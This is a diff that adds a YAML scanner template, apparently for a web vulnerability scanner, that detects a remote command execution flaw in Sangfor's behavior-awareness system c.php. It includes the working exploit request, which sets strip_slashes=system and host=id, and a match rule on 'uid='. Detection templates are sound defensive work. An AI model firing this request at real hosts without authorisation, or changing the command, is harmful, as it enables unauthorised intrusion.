@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-sangfor-bhgan-zhi-cphp-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/tool/log/c.php?strip_slashes=system&host=id"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "strip_slashes 指定回调函数，host 作为其参数执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      uid=
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: 深信服行为感知
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服行为感知系统 c.php 远程命令执行漏洞
+    Description: |
+      深信服行为感知系统（与 EDR 共用模板）/tool/log/c.php 的 strip_slashes 参数可指定任意回调函数，host 参数作为其入参，形成任意命令执行。
+      判定依据：payload 仅执行 id（只读），响应包含 uid= 即证明命令执行。
+      已知边界：Windows 部署（id 不存在）时不命中。
+    Solution: |
+      删除 c.php 调试接口或对回调函数做白名单；升级官方补丁。
+  en:
+    Name: Sangfor Behavior Awareness c.php RCE
+    Description: |
+      The strip_slashes parameter of c.php selects an arbitrary callback and host is passed as its argument, yielding command execution. Detection: the payload only runs id; uid= proves execution.
+      Known limits: Windows hosts (no id) do not hit.
+    Solution: |
+      Remove the debug endpoint or whitelist callbacks; apply patches.
